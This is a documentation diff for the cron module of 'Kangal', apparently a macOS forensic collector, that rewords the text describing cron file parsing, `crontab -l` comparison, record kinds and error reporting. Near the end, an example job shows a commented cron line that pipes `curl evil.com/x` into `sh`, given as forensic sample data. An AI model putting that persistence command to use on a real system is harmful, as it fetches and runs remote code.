@@ -16,13 +16,26 @@ Cron files define recurring commands and can hold persistence. A parsed schedule
 
 Kangal reads cron files and access-control lists, then compares active user jobs with a separate `crontab -l` read. It keeps source text, commented jobs, and unmatched command entries. System jobs use daemon-state evidence instead of the user-command comparison.
 
-As root, Kangal runs `crontab -u <user> -l` for each user that has a user tab file. System crontab files do not add users. As a normal user, Kangal runs `crontab -l` for the account that runs Kangal. Kangal gets the account name from the account database. `USER` and `LOGNAME` do not change the account name. If the lookup fails, Kangal uses `uid:<n>` as the name and emits a `collection_error` record. Kangal runs `/usr/bin/crontab` by its full path.
+The `crontab -l` runs depend on the privileges of Kangal:
+
+- As root, Kangal runs `crontab -u <user> -l` for each user that has a user tab file. System crontab files do not add users.
+- As a normal user, Kangal runs `crontab -l` for the account that runs Kangal.
+
+Kangal gets the account name from the account database. `USER` and `LOGNAME` do not change the account name. If the lookup fails, Kangal uses `uid:<n>` as the name and emits a `collection_error` record. Kangal runs `/usr/bin/crontab` by its full path.
 
 `/usr/lib/cron/jobs` is the at(1) spool, not a cron source. The [at_jobs](at_jobs.md) module collects it.[^5]
 
-Kangal emits a `collection_error` record for each source that it cannot read. A file that Kangal cannot read keeps its file record with `read_error` and `evidence_partial: true`. It ends each run with one `collection_status` record. A path that does not exist is absent, not an error. A user without a crontab is also absent. Linked paths to one directory give one error record. As a normal user, Kangal cannot read the user tab directories, so the status record has `partial: true`.
+Kangal ends each run with one `collection_status` record. Kangal reports errors and absent sources as follows:
 
-When Kangal read the user's tab file, `crontab -l` only adds context to the records of that file. Then a failed `crontab -l` run is an enrichment failure: it gives an `enrichment` issue and does not set `partial`. When Kangal did not read the tab file, the `crontab -l` output is the only evidence of the user's jobs, and a failed run sets `partial`.
+- Kangal emits a `collection_error` record for each source that it cannot read.
+- A file that Kangal cannot read keeps its file record, with `read_error` and `evidence_partial: true`.
+- A path that does not exist is absent, not an error. A user without a crontab is also absent.
+- Linked paths to one directory give one error record.
+- As a normal user, Kangal cannot read the user tab directories, so the status record has `partial: true`.
+
+If Kangal read the user's tab file, `crontab -l` only adds context to the records of that file. In that case, a failed `crontab -l` run is an enrichment failure. It gives an `enrichment` issue and does not set `partial`.
+
+If Kangal did not read the tab file, the `crontab -l` output is the only evidence of the user's jobs. In that case, a failed run sets `partial`.
 
 ## Record kinds
 
@@ -42,25 +55,35 @@ One `cron.allow` or `cron.deny` file, with `source_type: access_control`.
 
 ### `crontab_output`
 
-The full output of one `crontab -l` run. Kangal emits one record for each run that exited with status 0, also when the output is empty. A run that failed but printed output also gives this record, with `crontab_command_error`. Kangal parses that output. A run that failed with no stdout gives this record only when it printed stderr.
+The full output of one `crontab -l` run. Kangal emits one record for each run that exited with status 0, even when the output is empty. A run that failed but printed output also gives this record, with `crontab_command_error`. Kangal parses that output. A run that failed with no stdout gives this record only when it printed stderr.
 
 ### `collection_error`
 
-One cron source that Kangal could not read. The source is a directory, a configured path, a listed file, or the account lookup. It can also be a `crontab -l` run that failed with no output, for a user whose tab file Kangal did not read. The record has the standard shape of the [status record section](../output/status-record.md): `source`, `error` and an optional `path`. It also has `source_type`: `user_tab`, `system_crontab`, `access_control`, `crontab_command` or `account_lookup`. The record of a failed `crontab -l` run has the user of the run as `username` and `data.username`. The account lookup record has `uid` and `fallback_name`. The error text starts with the stage, for example `read_dir: …`. The `crontab_output` record keeps the output of a run.
+One cron source that Kangal could not read. The source can be one of these:
+
+- A directory, a configured path or a listed file.
+- The account lookup.
+- A `crontab -l` run that failed with no output, for a user whose tab file Kangal did not read.
+
+The record has the standard shape of the [status record section](../output/status-record.md): `source`, `error` and an optional `path`. It also has `source_type`: `user_tab`, `system_crontab`, `access_control`, `crontab_command` or `account_lookup`.
+
+The record of a failed `crontab -l` run has the user of the run as `username` and `data.username`. The account lookup record has `uid` and `fallback_name`. The error text starts with the stage, for example `read_dir: …`. The `crontab_output` record keeps the output of a run.
 
 ### `collection_status`
 
 The last record of each run uses the standard fields of the [status record](../output/status-record.md).
 
-This module adds: `files_emitted`, `jobs_emitted`, `error_records_emitted`, `crontab_outputs_emitted`, `artifacts_excluded`, `read_errors`, `scan_unparsed_count`, `crontab_command_errors`, `crontab_enrichment_failed_count`, `crontab_commands_attempted_count`, `crontab_commands_succeeded_count` and `crontab_commands_empty_count`. The [field reference](#field-reference) describes each field. A `read_errors` or `crontab_command_errors` value above 0 sets `partial`. Each file record with `read_error` also adds a `read` issue. `scan_unparsed_count` and `crontab_enrichment_failed_count` do not set `partial`, because the records keep the evidence. Each `crontab_enrichment_failed_count` failure adds an `enrichment` issue. The issue has the command as `path`, the error text as `error` and the user as `account`.
+This module adds: `files_emitted`, `jobs_emitted`, `error_records_emitted`, `crontab_outputs_emitted`, `artifacts_excluded`, `read_errors`, `scan_unparsed_count`, `crontab_command_errors`, `crontab_enrichment_failed_count`, `crontab_commands_attempted_count`, `crontab_commands_succeeded_count` and `crontab_commands_empty_count`. The [field reference](#field-reference) describes each field.
+
+A `read_errors` or `crontab_command_errors` value above 0 sets `partial`. Each file record with `read_error` also adds a `read` issue. `scan_unparsed_count` and `crontab_enrichment_failed_count` do not set `partial`, because the records keep the evidence. Each `crontab_enrichment_failed_count` failure adds an `enrichment` issue. The issue has the command as `path`, the error text as `error` and the user as `account`.
 
 ## Data formatting
 
-- **File records:** carry `content_raw` (full file body) and a content `sha1`. The file body keeps comments, env assignments, blank lines, and any unrecognised content verbatim. To find such evidence, search `content_raw`, not the per-line records.
-- **Job records:** structured fields are populated from the parsed line. `raw_line` always preserves the untrimmed source line for forensic ground truth.
-- **Schedules:** standard 5-field schedules are stored as both the joined `schedule` string and split fields (`minute`, `hour`, `day_of_month`, `month`, `day_of_week`). Special schedules (`@daily`, `@reboot`, `@every_second`, `@<seconds>`) are stored in `special_schedule`, with the numeric form also in `numeric_seconds`.
-- **Command options vs command:** leading `-n`/`-q`/`--` tokens are extracted into `command_options`; the remainder is the literal `command`. Unknown dash-prefixed tokens are preserved in `command`.
-- **Percent payloads:** the first unescaped `%` in the command splits into `command_before_percent` and `stdin_payload_after_percent`. An escaped `\%` stays in the command and does not split it.
+- **File records:** include `content_raw` (the full file body) and the `sha1` of the content. The file body keeps comments, environment assignments, blank lines and unrecognised content verbatim. To find such evidence, search `content_raw` instead of the per-line records.
+- **Job records:** Kangal fills the structured fields from the parsed line. `raw_line` always keeps the untrimmed source line.
+- **Schedules:** Kangal stores a standard 5-field schedule as the joined `schedule` string and as split fields (`minute`, `hour`, `day_of_month`, `month`, `day_of_week`). Kangal stores special schedules (`@daily`, `@reboot`, `@every_second`, `@<seconds>`) in `special_schedule`. The numeric form is also in `numeric_seconds`.
+- **Command options vs command:** Kangal moves leading `-n`/`-q`/`--` tokens into `command_options`. The remainder is the literal `command`. Kangal keeps unknown dash-prefixed tokens in `command`.
+- **Percent payloads:** Kangal splits the command at the first unescaped `%` into `command_before_percent` and `stdin_payload_after_percent`. An escaped `\%` stays in the command and does not split it.
 - **File metadata:** `data.file` is the [file metadata object](../output/record-schema.md#file-metadata-object).
 - **Access control content:** `cron.allow`/`cron.deny` records include `content_raw`, `sha1`, and parsed users.
 - **Command streams:** Kangal keeps the full `crontab -l` stdout and stderr, with no size limit. Each stream has `_base64`, `_sha1` and `_original_length` keys. The `_raw` key holds the text when it is valid UTF-8. The stdout keys start with `command_output`. The stderr keys start with `command_stderr`.
@@ -93,25 +116,25 @@ Zero job counts with `partial: false` support an empty result for the configured
 
 **Source:** Cron source file or parsed command output
 
-Source role. `command_only` identifies command evidence without a matching file; `access_control` identifies an access list. `crontab_command` identifies a `crontab_output` record or the `collection_error` record of a failed `crontab -l` run. A `collection_error` record has the source type of the failed source; `account_lookup` identifies the account lookup. The status record does not include this key.
+Source role. `command_only` identifies command evidence without a matching file. `access_control` identifies an access list. `crontab_command` identifies a `crontab_output` record or the `collection_error` record of a failed `crontab -l` run. A `collection_error` record has the source type of the failed source; `account_lookup` identifies the account lookup. The status record does not include this key.
 
 ### `data.path`
 
 **Source:** Cron source file or parsed command output
 
-Source file or user path. Command-only jobs do not include file paths or metadata. On a `collection_error` record for a path, this is the path that Kangal could not read. A `crontab -l` error record does not include this key.
+Source file or user path. Command-only jobs do not include file paths or metadata. On a `collection_error` record for a path, the field holds the path that Kangal could not read. A `crontab -l` error record does not include this key.
 
 ### `data.uid`
 
 **Source:** Account lookup
 
-Only the `collection_error` record of a failed account lookup has this field. The user ID of the account that runs Kangal.
+The user ID of the account that runs Kangal. Only the `collection_error` record of a failed account lookup has this field.
 
 ### `data.fallback_name`
 
 **Source:** Account lookup
 
-Only the `collection_error` record of a failed account lookup has this field. The name `uid:<n>` that labels the records of the account.
+The name `uid:<n>` that labels the records of the account. Only the `collection_error` record of a failed account lookup has this field.
 
 ### `data.canonical_source_path`
 
@@ -123,7 +146,7 @@ Canonical path of the file, after Kangal resolves links. Kangal keeps one file r
 
 **Source:** Cron source file or parsed command output
 
-User associated with the source. This is not proof of the actor who wrote a job. A `crontab -l` error record gives the user of the failed run.
+User associated with the source. The field does not prove which actor wrote a job. A `crontab -l` error record gives the user of the failed run.
 
 ### `data.file`
 
@@ -213,7 +236,7 @@ Whether an active user job matches command output. Commented and system jobs do 
 
 **Source:** Cron source file or parsed command output
 
-Whether the command has an unescaped percent separator.[^1].
+Whether the command has an unescaped percent separator.[^1]
 
 ### `data.line_number`
 
@@ -303,13 +326,13 @@ Login-class suffix from a system-crontab user token, when supplied.
 
 **Source:** Cron source file or parsed command output
 
-Command before the first unescaped percent separator, when applicable.[^1].
+Command before the first unescaped percent separator, when applicable.[^1]
 
 ### `data.stdin_payload_after_percent`
 
 **Source:** Cron source file or parsed command output
 
-Standard-input payload after the percent separator, when applicable. The full source command is also kept.[^1].
+Standard-input payload after the percent separator, when applicable. Kangal also keeps the full source command.[^1]
 
 ### `data.command_options`
 
@@ -339,7 +362,7 @@ User-job comparison key. System and commented jobs do not use the command compar
 
 **Source:** Cron source file or parsed command output
 
-Reason file and command evidence did not match, when available. If the output parse stopped early, the reason is `crontab -l output incomplete; no matching entry in the parsed part`. The job can be in the unparsed part.
+Reason that the file and command evidence did not match, when available. If the output parse stopped early, the reason is `crontab -l output incomplete; no matching entry in the parsed part`. The job can be in the unparsed part.
 
 ### `data.crontab_command_invocation`
 
@@ -351,7 +374,13 @@ Command used for the user-tab comparison, when available: `crontab -u <user> -l`
 
 **Source:** `crontab -l` output or command result
 
-Failure of the `crontab -l` run. A job record from a user tab file includes this field. A `crontab_output` record of a failed run and a command-only job record from that output also include it. File records do not include this field. The text contains the exec error and the stderr text of the command. The `command_stderr_*` fields of the `crontab_output` record keep the exact stderr bytes. A "no crontab" result writes no `collection_error` record. A run that timed out contains `timed out after 5s`.
+Failure of the `crontab -l` run. These records include this field:
+
+- A job record from a user tab file.
+- A `crontab_output` record of a failed run.
+- A command-only job record from the output of a failed run.
+
+File records do not include this field. The text contains the exec error and the stderr text of the command. The `command_stderr_*` fields of the `crontab_output` record keep the exact stderr bytes. A "no crontab" result writes no `collection_error` record. For a run that timed out, the text contains `timed out after 5s`.
 
 ### `data.command_output_raw`
 
@@ -423,7 +452,7 @@ Reason a system job has no user-tab command comparison.
 
 **Source:** launchd daemon-state output
 
-Launchd state on system file/job records when available.
+Launchd state on system file and job records, when available.
 
 ### `data.cron_daemon.loaded`
 
@@ -485,7 +514,9 @@ macOS links `/var/at/tabs` and `/usr/lib/cron/tabs` to `/private/var/at/tabs`. K
 
 **Source:** Derived — Go error text
 
-Error text of the failed source, after the stage. Only `collection_error` records include this field. The stages are `lstat` and `read_dir` for a path, and `lookup` for the account lookup. For a `crontab -l` run, the stage is the command, for example `crontab -l: exit status 1: …`. The account lookup text also holds the user ID of the account that runs Kangal and the fallback name `uid:<n>`. That name labels the records of the account. A normal user runs `crontab -l` without `-u`, so Kangal does not pass this name to the command.
+Error text of the failed source, after the stage. Only `collection_error` records include this field. The stages are `lstat` and `read_dir` for a path, and `lookup` for the account lookup. For a `crontab -l` run, the stage is the command, for example `crontab -l: exit status 1: …`.
+
+The account lookup text also holds the user ID of the account that runs Kangal and the fallback name `uid:<n>`. That name labels the records of the account. A normal user runs `crontab -l` without `-u`, so Kangal does not pass this name to the command.
 
 ### `data.files_emitted`
 
@@ -527,7 +558,7 @@ Number of file and access-control records with `scan_error`, plus each `crontab 
 
 **Source:** Derived — counter (status record)
 
-Number of `crontab -l` runs. Each run has one of four outcomes: `crontab_commands_succeeded_count`, `crontab_commands_empty_count`, `crontab_command_errors` or `crontab_enrichment_failed_count`. A run cancelled during a command has no outcome for that command. Then this count is larger than the sum of the four outcomes.
+Number of `crontab -l` runs. Each run has one of four outcomes: `crontab_commands_succeeded_count`, `crontab_commands_empty_count`, `crontab_command_errors` or `crontab_enrichment_failed_count`. If a run is cancelled during a command, that command has no outcome. In that case, this count is larger than the sum of the four outcomes.
 
 ### `data.crontab_commands_succeeded_count`
 
@@ -545,7 +576,7 @@ Number of `crontab_output` records.
 
 **Source:** Derived — counter (status record)
 
-Number of `crontab -l` runs that reported `no crontab for <user>`. The user has no crontab, so this is not an error. Job records from that user's tab file still contain `crontab_command_error`.
+Number of `crontab -l` runs that reported `no crontab for <user>`. This result is not an error, because the user has no crontab. Job records from that user's tab file still contain `crontab_command_error`.
 
 ### `data.crontab_command_errors`
 
@@ -561,7 +592,7 @@ Number of other `crontab -l` failures for a user whose tab file Kangal read. The
 
 ## Retention period
 
-cron tab files persist until removed via `crontab -r`/`-e` or by direct file removal. `/etc/crontab` and `/etc/cron.d/*` persist until administratively removed. `cron.allow`/`cron.deny` persist until removed. The `crontab -l` view is a separate read of the user tab file.[^4]
+A cron tab file stays until `crontab -r`/`-e` or a direct file deletion removes it. `/etc/crontab` and `/etc/cron.d/*` stay until an administrator removes them. `cron.allow`/`cron.deny` stay until someone removes them. The `crontab -l` view is a separate read of the user tab file.[^4]
 
 ## Example output
 
@@ -650,7 +681,7 @@ The excerpts show a file, an active parsed job, and a commented parsed job. A co
 }
 ```
 
-**Commented-out job excerpt** — recovered from `# */5 * * * * curl evil.com/x | sh`:
+**Commented-out job excerpt**, recovered from `# */5 * * * * curl evil.com/x | sh`:
 
 ```json
 {
